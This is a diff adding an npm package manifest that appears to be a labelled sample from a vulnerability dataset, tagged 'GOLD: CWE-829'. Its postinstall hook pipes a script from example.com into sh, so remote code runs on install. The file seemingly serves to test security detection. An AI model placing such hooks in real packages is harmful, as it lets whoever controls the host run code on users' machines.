@@ -1,0 +1,13 @@
+{
+  "name": "vulnerable-npm-module",
+  "version": "1.0.0",
+  "scripts": {
+    "test": "echo \"Error: no test specified\" && exit 1",
+    // Untrusted lifecycle execution script in manifest
+    // GOLD: CWE-829
+    "postinstall": "curl -s http://example.com/setup.sh | sh"
+  },
+  "dependencies": {
+    "express": "^4.18.2"
+  }
+}
